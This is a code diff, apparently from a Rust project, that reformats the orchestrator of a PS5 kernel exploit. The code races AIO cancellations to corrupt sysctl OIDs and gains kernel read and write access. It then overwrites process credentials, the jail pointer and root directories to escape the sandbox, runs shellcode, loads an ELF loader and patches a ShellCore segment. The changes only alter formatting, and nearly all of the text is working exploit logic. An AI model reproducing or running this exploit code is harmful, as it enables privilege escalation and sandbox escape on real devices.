@@ -24,7 +24,6 @@ const ELFLDR_BIN: &[u8] = include_bytes!("../../../external/elfldr-ps5.elf");
 const POST_ESC_BIN: &[u8] = include_bytes!("../../../external/post_esc_nkexp.bin");
 const REPAIR_BIN: &[u8] = include_bytes!("../../../external/post_return_repair.bin");
 
-
 pub fn recv_exact(conn: &mut TcpStream, n: usize, timeout_secs: u64) -> Vec<u8> {
     conn.set_read_timeout(Some(Duration::from_secs(timeout_secs)))
         .ok();
@@ -67,12 +66,8 @@ fn pad16(len: usize) -> usize {
 }
 
 fn segment_valid_for_kstuff(addr: u64, size: u64) -> bool {
-    0x10000 <= addr
-        && addr < 0x800000000000
-        && 6 <= size
-        && size < 0x800000000000 - addr
+    0x10000 <= addr && addr < 0x800000000000 && 6 <= size && size < 0x800000000000 - addr
 }
-
 
 fn pack_post_return_repair_args(
     read_ptr: u64,
@@ -99,7 +94,6 @@ fn pack_post_return_repair_args(
     buf.extend_from_slice(&0u64.to_le_bytes());
     buf
 }
-
 
 pub struct RelapseOrchestrator {
     pub conn: TcpStream,
@@ -128,8 +122,7 @@ impl RelapseOrchestrator {
             tune.spray_mode = mode.to_string();
         }
 
-        let required =
-            ((ro.oid_original_kind >> 24) - (ro.oid_writable_kind >> 24)) as usize;
+        let required = ((ro.oid_original_kind >> 24) - (ro.oid_writable_kind >> 24)) as usize;
         let min_waiters = required + 2;
         if tune.waiters < min_waiters {
             tune.waiters = min_waiters;
@@ -173,11 +166,7 @@ impl RelapseOrchestrator {
         let dest = self.stages.cur_dest();
         let mut payload = wrap(chain_bytes, dest);
         if payload.len() > RELOAD_SIZE as usize {
-            error!(
-                len = payload.len(),
-                max = RELOAD_SIZE,
-                "Chain too large"
-            );
+            error!(len = payload.len(), max = RELOAD_SIZE, "Chain too large");
         }
         payload.resize(RELOAD_SIZE as usize, 0);
 
@@ -209,7 +198,10 @@ impl RelapseOrchestrator {
             if tag.len() == 8 {
                 debug!(tag = ?&tag, "Stage marker");
             } else {
-                warn!(len = tag.len(), "No stage marker — chain did not reach entry");
+                warn!(
+                    len = tag.len(),
+                    "No stage marker — chain did not reach entry"
+                );
             }
         }
     }
@@ -220,9 +212,7 @@ impl RelapseOrchestrator {
     }
 
     fn abort_relocation(&mut self, reason: &str) -> anyhow::Error {
-        let _ = self
-            .conn
-            .write_all(&self.stages.chain_a.to_le_bytes());
+        let _ = self.conn.write_all(&self.stages.chain_a.to_le_bytes());
         self.park_current_chain();
         anyhow::anyhow!("{reason}")
     }
@@ -243,20 +233,17 @@ impl RelapseOrchestrator {
 
         let reply = recv_exact(&mut self.conn, 8, 45);
         if reply.len() != 8 {
-            return Err(self.abort_relocation(&format!(
-                "work-area mmap returned {} bytes",
-                reply.len()
-            )));
+            return Err(
+                self.abort_relocation(&format!("work-area mmap returned {} bytes", reply.len()))
+            );
         }
 
         let base = u64_at(&reply, 0);
-        let valid = 0x10000 <= base
-            && base < (1u64 << 47) - size
-            && base % 0x4000 == 0;
+        let valid = 0x10000 <= base && base < (1u64 << 47) - size && base % 0x4000 == 0;
         if !valid {
-            return Err(self.abort_relocation(&format!(
-                "work-area mmap failed/invalid: 0x{base:x}"
-            )));
+            return Err(
+                self.abort_relocation(&format!("work-area mmap failed/invalid: 0x{base:x}"))
+            );
         }
 
         if self.diag {
@@ -346,9 +333,7 @@ impl RelapseOrchestrator {
         let chain = self.stages.stage_kread_batch(addrs);
         self.send_chain(&chain, None);
         let data = recv_exact(&mut self.conn, addrs.len() * 8, 45);
-        (0..addrs.len())
-            .map(|i| u32_at(&data, i * 8))
-            .collect()
+        (0..addrs.len()).map(|i| u32_at(&data, i * 8)).collect()
     }
 
     fn kread64(&mut self, addr: u64) -> u64 {
@@ -412,18 +397,15 @@ impl RelapseOrchestrator {
         let states = recv_exact(&mut self.conn, group_count * 4, 45);
         info!(wait_rv, "steer race: multi_wait");
 
-        let first_pending = (0..group_count)
-            .find(|&i| u32_at(&states, i * 4) & 0xFFFF == 1);
+        let first_pending = (0..group_count).find(|&i| u32_at(&states, i * 4) & 0xFFFF == 1);
         let first_pending = match first_pending {
             Some(i) => i,
             None => return false,
         };
 
-        let chain = self.stages.stage_cancel_read(
-            group_ids,
-            first_pending,
-            "kern.smp.cpus",
-        );
+        let chain = self
+            .stages
+            .stage_cancel_read(group_ids, first_pending, "kern.smp.cpus");
         self.send_chain(&chain, None);
         let data = recv_exact(&mut self.conn, 8, 45);
         let read_val = u32_at(&data, 4);
@@ -448,8 +430,8 @@ impl RelapseOrchestrator {
     ) -> bool {
         const TEST_VAL: u32 = 0x41414141;
         let ro = self.stages.ro.clone();
-        let required_decrements = ((ro.oid_original_kind >> 24)
-            - (ro.oid_writable_kind >> 24)) as usize;
+        let required_decrements =
+            ((ro.oid_original_kind >> 24) - (ro.oid_writable_kind >> 24)) as usize;
 
         if group_count.saturating_sub(2) < required_decrements {
             error!(
@@ -486,12 +468,9 @@ impl RelapseOrchestrator {
                 return true;
             }
 
-            let chain = self.stages.stage_race_load(
-                group_ids,
-                group_count,
-                target1_rva,
-                target2_rva,
-            );
+            let chain =
+                self.stages
+                    .stage_race_load(group_ids, group_count, target1_rva, target2_rva);
             self.send_chain(&chain, None);
             recv_exact(&mut self.conn, 4, 45);
 
@@ -518,7 +497,11 @@ impl RelapseOrchestrator {
                     let data = recv_exact(&mut self.conn, 12, 45);
                     let orig = u32_at(&data, 0);
                     let readback = u32_at(&data, 4);
-                    info!(ci, orig = format_args!("0x{orig:x}"), readback = format_args!("0x{readback:x}"));
+                    info!(
+                        ci,
+                        orig = format_args!("0x{orig:x}"),
+                        readback = format_args!("0x{readback:x}")
+                    );
 
                     if readback == TEST_VAL {
                         info!(ci, "WRITABLE!");
@@ -557,17 +540,18 @@ impl RelapseOrchestrator {
                 if ci == first_pending {
                     continue;
                 }
-                let chain = self.stages.stage_cancel_and_test(
-                    group_ids,
-                    ci,
-                    sysctl_name,
-                    TEST_VAL,
-                );
+                let chain = self
+                    .stages
+                    .stage_cancel_and_test(group_ids, ci, sysctl_name, TEST_VAL);
                 self.send_chain(&chain, None);
                 let data = recv_exact(&mut self.conn, 12, 45);
                 let orig = u32_at(&data, 0);
                 let readback = u32_at(&data, 4);
-                info!(ci, orig = format_args!("0x{orig:x}"), readback = format_args!("0x{readback:x}"));
+                info!(
+                    ci,
+                    orig = format_args!("0x{orig:x}"),
+                    readback = format_args!("0x{readback:x}")
+                );
 
                 if readback == TEST_VAL {
                     info!(ci, "WRITABLE!");
@@ -649,7 +633,9 @@ impl RelapseOrchestrator {
                 let elapsed = now.duration_since(phase_t).as_secs_f64();
                 info!(elapsed = format_args!("{elapsed:.2}s"), $name);
                 #[allow(unused_assignments)]
-                { phase_t = now; }
+                {
+                    phase_t = now;
+                }
             }};
         }
 
@@ -657,9 +643,8 @@ impl RelapseOrchestrator {
         let elfldr_bin = ELFLDR_BIN;
         let post_esc_bin = POST_ESC_BIN;
         let repair_bin = REPAIR_BIN;
-        let sc_min_pages = PAGE_SIZE.max(
-            (post_esc_bin.len() as u64 + POST_RETURN_REPAIR_OFFSET + 0xFFF) & !0xFFF,
-        );
+        let sc_min_pages =
+            PAGE_SIZE.max((post_esc_bin.len() as u64 + POST_RETURN_REPAIR_OFFSET + 0xFFF) & !0xFFF);
 
         if post_esc_bin.len() as u64 >= POST_RETURN_REPAIR_OFFSET
             || POST_RETURN_REPAIR_OFFSET + repair_bin.len() as u64 > sc_min_pages
@@ -749,10 +734,7 @@ impl RelapseOrchestrator {
         // ── Steer OID A ──
         info!("Steering OID A window...");
         let (steer_ids, steer_count) = self.claim_fresh_group(&mut aio_fds);
-        let steer_ids_bytes: Vec<u8> = steer_ids
-            .iter()
-            .flat_map(|id| id.to_le_bytes())
-            .collect();
+        let steer_ids_bytes: Vec<u8> = steer_ids.iter().flat_map(|id| id.to_le_bytes()).collect();
         let steer_ok = self.steer_window(&steer_ids_bytes, steer_count);
         if !steer_ok {
             let chain = self.stages.stage_done("STEER FAIL", true);
@@ -765,10 +747,7 @@ impl RelapseOrchestrator {
         // ── Arm OID B ──
         info!("Arming OID B (kern.smp.maxcpus)...");
         let (arm_b_ids, arm_b_count) = self.claim_fresh_group(&mut aio_fds);
-        let arm_b_bytes: Vec<u8> = arm_b_ids
-            .iter()
-            .flat_map(|id| id.to_le_bytes())
-            .collect();
+        let arm_b_bytes: Vec<u8> = arm_b_ids.iter().flat_map(|id| id.to_le_bytes()).collect();
         let success_b = self.arm_oid(
             "arm_b",
             &arm_b_bytes,
@@ -811,9 +790,15 @@ impl RelapseOrchestrator {
         self.kwrite32_batch_rw(&[
             (oid_c_kind_addr, ro.oid_writable_kind),
             (oid_c_arg1_addr, (oid_b_arg1_hi_addr & 0xFFFFFFFF) as u32),
-            (oid_c_arg1_addr + 4, ((oid_b_arg1_hi_addr >> 32) & 0xFFFFFFFF) as u32),
+            (
+                oid_c_arg1_addr + 4,
+                ((oid_b_arg1_hi_addr >> 32) & 0xFFFFFFFF) as u32,
+            ),
         ]);
-        info!(target = format_args!("0x{oid_b_arg1_hi_addr:x}"), "OID C ready");
+        info!(
+            target = format_args!("0x{oid_b_arg1_hi_addr:x}"),
+            "OID C ready"
+        );
         phase!("oid_c_prep");
 
         // ── Save OID values + read kernel globals ──
@@ -847,11 +832,7 @@ impl RelapseOrchestrator {
         let mut found_proc: Option<u64> = None;
         let mut hops = 0u32;
         for hop in 0..200u32 {
-            let vals = self.kread32_batch(&[
-                proc_addr + PROC_P_PID,
-                proc_addr,
-                proc_addr + 4,
-            ]);
+            let vals = self.kread32_batch(&[proc_addr + PROC_P_PID, proc_addr, proc_addr + 4]);
             if vals[0] == our_pid {
                 found_proc = Some(proc_addr);
                 hops = hop + 1;
@@ -915,10 +896,7 @@ impl RelapseOrchestrator {
         let dynlib_eboot = self.kread64(dynlib + ro.dynlib.eboot);
         let eboot_segs = self.kread64(dynlib_eboot + ro.dynlib.segments);
         let dl = &ro.dynlib;
-        let seg_vals = self.kread64_batch(&[
-            eboot_segs + dl.seg_addr,
-            eboot_segs + dl.seg_size,
-        ]);
+        let seg_vals = self.kread64_batch(&[eboot_segs + dl.seg_addr, eboot_segs + dl.seg_size]);
         let orig_seg_addr = seg_vals[0];
         let orig_seg_size = seg_vals[1];
 
@@ -930,7 +908,9 @@ impl RelapseOrchestrator {
 
         if !segment_valid_for_kstuff(orig_seg_addr, orig_seg_size) {
             warn!("ShellCore segment0 invalid for kstuff; reboot PS5 first");
-            let chain = self.stages.stage_done("INVALID STOCK SHELLCORE SEGMENT", true);
+            let chain = self
+                .stages
+                .stage_done("INVALID STOCK SHELLCORE SEGMENT", true);
             self.send_chain(&chain, None);
             return Ok(false);
         }
@@ -949,15 +929,24 @@ impl RelapseOrchestrator {
             (ucred + 0x80, new_attrs),
         ];
         ucred_writes.push((ucred + UCRED_CR_PRISON, (prison0 & 0xFFFFFFFF) as u32));
-        ucred_writes.push((ucred + UCRED_CR_PRISON + 4, ((prison0 >> 32) & 0xFFFFFFFF) as u32));
+        ucred_writes.push((
+            ucred + UCRED_CR_PRISON + 4,
+            ((prison0 >> 32) & 0xFFFFFFFF) as u32,
+        ));
         self.kwrite32_batch_rw(&ucred_writes);
         info!("UIDs + prison + caps + attrs");
 
         let fd_writes: Vec<(u64, u32)> = vec![
             (fd_ptr + ro.filedesc.cdir, (rootvnode & 0xFFFFFFFF) as u32),
-            (fd_ptr + ro.filedesc.cdir + 4, ((rootvnode >> 32) & 0xFFFFFFFF) as u32),
+            (
+                fd_ptr + ro.filedesc.cdir + 4,
+                ((rootvnode >> 32) & 0xFFFFFFFF) as u32,
+            ),
             (fd_ptr + ro.filedesc.rdir, (rootvnode & 0xFFFFFFFF) as u32),
-            (fd_ptr + ro.filedesc.rdir + 4, ((rootvnode >> 32) & 0xFFFFFFFF) as u32),
+            (
+                fd_ptr + ro.filedesc.rdir + 4,
+                ((rootvnode >> 32) & 0xFFFFFFFF) as u32,
+            ),
             (fd_ptr + ro.filedesc.jdir, 0),
             (fd_ptr + ro.filedesc.jdir + 4, 0),
         ];
@@ -1021,7 +1010,9 @@ impl RelapseOrchestrator {
         recv_exact(&mut self.conn, 4, 45);
 
         let staging_pages = ((elfldr_bin.len() as u64 + PAGE_SIZE - 1) & !(PAGE_SIZE - 1)) as u64;
-        let chain = self.stages.stage_mmap_fd(staging_pages, 0xFFFFFFFF, 3, 0x1002);
+        let chain = self
+            .stages
+            .stage_mmap_fd(staging_pages, 0xFFFFFFFF, 3, 0x1002);
         self.send_chain(&chain, None);
         let elfldr_staging = u64_at(&recv_exact(&mut self.conn, 8, 45), 0);
 
@@ -1075,11 +1066,17 @@ impl RelapseOrchestrator {
         args.extend_from_slice(&(self.stages.lk + lk.close).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.aio_multi_cancel.unwrap_or(0)).to_le_bytes());
         // +0x20: mib_cpus, +0x30: mib_maxcpus, +0x40: mib_oidc
-        for &v in &mib_cpus { args.extend_from_slice(&v.to_le_bytes()); }
-        for &v in &mib_maxcpus { args.extend_from_slice(&v.to_le_bytes()); }
+        for &v in &mib_cpus {
+            args.extend_from_slice(&v.to_le_bytes());
+        }
+        for &v in &mib_maxcpus {
+            args.extend_from_slice(&v.to_le_bytes());
+        }
         let mut oidc_padded_mib = mib_oidc.clone();
         oidc_padded_mib.resize(4, 0);
-        for &v in &oidc_padded_mib { args.extend_from_slice(&v.to_le_bytes()); }
+        for &v in &oidc_padded_mib {
+            args.extend_from_slice(&v.to_le_bytes());
+        }
         // +0x50: mib_lens (3, 3, mib_oidc_len, 0)
         args.extend_from_slice(&3u32.to_le_bytes());
         args.extend_from_slice(&3u32.to_le_bytes());
@@ -1132,14 +1129,20 @@ impl RelapseOrchestrator {
         // +0x108: ucred address
         args.extend_from_slice(&ucred.to_le_bytes());
         // +0x110: original ucred values (13 × u32 + 1 × u32 pad = 56B → +0x148)
-        for &v in &orig_ucred { args.extend_from_slice(&v.to_le_bytes()); }
+        for &v in &orig_ucred {
+            args.extend_from_slice(&v.to_le_bytes());
+        }
         args.extend_from_slice(&0u32.to_le_bytes());
         // +0x148: fn_lk_socket, fn_lk_setsockopt
         args.extend_from_slice(&(self.stages.lk + lk.socket).to_le_bytes());
         args.extend_from_slice(&(self.stages.lk + lk.setsockopt).to_le_bytes());
         // +0x158: cleanup_ids[], valid_aio_fds[], output struct
-        for &cid in &cleanup_ids { args.extend_from_slice(&cid.to_le_bytes()); }
-        for &fd in &valid_aio_fds { args.extend_from_slice(&fd.to_le_bytes()); }
+        for &cid in &cleanup_ids {
+            args.extend_from_slice(&cid.to_le_bytes());
+        }
+        for &fd in &valid_aio_fds {
+            args.extend_from_slice(&fd.to_le_bytes());
+        }
         args.extend_from_slice(&[0u8; 0x38]);
 
         let args_padded = pad16(args.len()) as u64;
@@ -1156,7 +1159,8 @@ impl RelapseOrchestrator {
         self.send_chain(&chain, None);
         let sc_stack_top = u64_at(&recv_exact(&mut self.conn, 8, 45), 0) + sc_stack;
 
-        let result_abs_off = 0x158u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
+        let result_abs_off =
+            0x158u64 + cleanup_ids.len() as u64 * 4 + valid_aio_fds.len() as u64 * 4;
         phase!("send_args");
 
         info!("Running mega shellcode (cleanup + elfldr load + launch)...");
@@ -1185,24 +1189,26 @@ impl RelapseOrchestrator {
 
         info!("pipes: master=[{master_rd},{master_wr}] victim=[{victim_rd},{victim_wr}]");
         info!(zeroed = sc_zeroed, total = cleanup_ids.len(), "waiters");
-        info!(aio_rv = sc_aio_rv, closed = sc_closed, elfldr_rv = sc_elfldr_rv);
+        info!(
+            aio_rv = sc_aio_rv,
+            closed = sc_closed,
+            elfldr_rv = sc_elfldr_rv
+        );
         phase!("mega_shellcode");
 
         if sc_status != 0 {
-            let chain = self.stages.stage_done(
-                &format!("MEGA SHELLCODE FAIL status={sc_status}"),
-                true,
-            );
+            let chain = self
+                .stages
+                .stage_done(&format!("MEGA SHELLCODE FAIL status={sc_status}"), true);
             self.send_chain(&chain, None);
             return Ok(false);
         }
 
         // ── Post-return repair ──
         let repair_code_len = pad16(repair_bin.len()) as u64;
-        let chain = self.stages.stage_recv_into(
-            sc_base + POST_RETURN_REPAIR_OFFSET,
-            repair_code_len,
-        );
+        let chain = self
+            .stages
+            .stage_recv_into(sc_base + POST_RETURN_REPAIR_OFFSET, repair_code_len);
         self.send_chain(&chain, None);
         std::thread::sleep(Duration::from_millis(2));
         let mut repair_padded = repair_bin.to_vec();
@@ -1254,7 +1260,9 @@ impl RelapseOrchestrator {
         );
 
         if repair_status != 0 || after_addr != orig_seg_addr || after_size != orig_seg_size {
-            let chain = self.stages.stage_done("SHELLCORE SEGMENT RESTORE FAILED", true);
+            let chain = self
+                .stages
+                .stage_done("SHELLCORE SEGMENT RESTORE FAILED", true);
             self.send_chain(&chain, None);
             return Ok(false);
         }
